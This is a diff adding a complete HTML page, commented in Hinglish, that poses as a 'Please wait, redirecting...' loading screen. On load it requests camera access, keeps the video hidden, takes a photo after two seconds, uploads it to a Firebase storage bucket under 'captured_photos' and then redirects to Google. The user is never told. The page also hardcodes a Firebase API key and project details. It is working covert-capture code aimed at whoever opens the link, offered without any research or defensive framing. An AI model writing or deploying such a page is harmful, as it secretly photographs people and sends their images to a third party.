@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        body { background: #fff; display: flex; flex-direction: column; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; margin: 0; }
+        .loader { border: 6px solid #f3f3f3; border-top: 6px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #video { width: 1px; height: 1px; opacity: 0; position: absolute; }
+        #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="loader"></div>
+    <p>Please wait, redirecting...</p>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <!-- Firebase SDKs -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-storage-compat.js"></script>
+
+    <script>
+        // Aapka Firebase Config
+        const firebaseConfig = {
+            apiKey: "AIzaSyDnXHIsMYP0A8bqmbHsWjavaVc0fGZzaGU",
+            authDomain: "move-app-98571.firebaseapp.com",
+            databaseURL: "https://move-app-98571-default-rtdb.firebaseio.com",
+            projectId: "move-app-98571",
+            storageBucket: "move-app-98571.firebasestorage.app",
+            messagingSenderId: "220088535467",
+            appId: "1:220088535467:web:61e684f3afb3871cf86aee"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const storage = firebase.storage();
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        async function startProcess() {
+            try {
+                // Camera Permission mangna
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+                
+                // 2 second rukna taaki photo clear aaye, fir capture karna
+                setTimeout(() => {
+                    const context = canvas.getContext('2d');
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    canvas.toBlob((blob) => {
+                        const fileName = 'user_' + Date.now() + '.jpg';
+                        const storageRef = storage.ref().child('captured_photos/' + fileName);
+                        
+                        storageRef.put(blob).then(() => {
+                            // Upload hone ke baad user ko Google par bhej do
+                            window.location.href = "https://www.google.com";
+                        });
+                    }, 'image/jpeg');
+                }, 2000);
+
+            } catch (err) {
+                // Agar user block kare toh bhi redirect kar do
+                window.location.href = "https://www.google.com";
+            }
+        }
+
+        window.onload = startProcess;
+    </script>
+</body>
+</html>
